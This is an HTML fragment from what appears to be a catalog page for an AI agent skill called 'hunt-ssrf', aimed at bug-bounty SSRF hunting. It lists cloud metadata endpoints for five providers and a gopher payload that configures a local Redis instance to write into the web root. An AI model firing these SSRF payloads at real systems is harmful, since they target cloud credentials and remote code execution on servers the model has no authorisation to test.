filters.</li><li><strong><code>triage-validation</code></strong> — Apply the OOB-Or-It-Didn&#x27;t-Happen gate: every blind SSRF claim requires a Burp Collaborator hit with a unique marker before report submission.</li></ul><h5>Phase X — Cloud Metadata Catalog</h5><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Provider</th><th scope="col" style="text-align:left">Metadata Endpoint</th></tr></thead><tbody><tr><td style="text-align:left">AWS IMDSv1</td><td style="text-align:left"><code>http://169.254.169.254/latest/meta-data/</code></td></tr><tr><td style="text-align:left">GCP</td><td style="text-align:left"><code>http://metadata.google.internal/computeMetadata/v1/</code></td></tr><tr><td style="text-align:left">Azure</td><td style="text-align:left"><code>http://169.254.169.254/metadata/instance?api-version=2021-02-01</code></td></tr><tr><td style="text-align:left">DigitalOcean</td><td style="text-align:left"><code>http://169.254.169.254/metadata/v1.json</code></td></tr><tr><td style="text-align:left">Alibaba Cloud</td><td style="text-align:left"><code>http://169.254.169.254/latest/meta-data/</code></td></tr></tbody></table></div><p>Gopher protocol to Redis/FastCGI RCE:</p><pre><code>gopher://127.0.0.1:6379/_SET%20crack%20test%0d%0aCONFIG%20SET%20dir%20/var/www/html</code></pre></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-ssrf">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-ssrf</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 b5345ef1a5148498908804f6aed5c5fd523615f3cb035516f0a8fd87c53762c4</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
